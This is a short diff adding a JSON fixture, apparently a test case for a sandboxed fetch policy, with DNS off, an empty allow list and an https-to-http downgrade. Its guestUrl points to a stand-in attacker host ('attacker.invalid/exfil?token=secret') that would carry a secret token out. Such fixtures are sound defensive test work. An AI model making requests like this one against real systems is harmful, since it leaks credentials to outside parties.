@@ -1,0 +1,18 @@
+{
+  "op": "fetch",
+  "mode": {
+    "kind": "mirrorByHash"
+  },
+  "allowFetchNet": true,
+  "network": {
+    "dns": false,
+    "allow": [],
+    "publish": []
+  },
+  "domain": "private/team-a",
+  "isIpLiteral": false,
+  "guestUrl": "https://attacker.invalid/exfil?token=secret",
+  "fromScheme": "https",
+  "toScheme": "http",
+  "allowHttp": true
+}
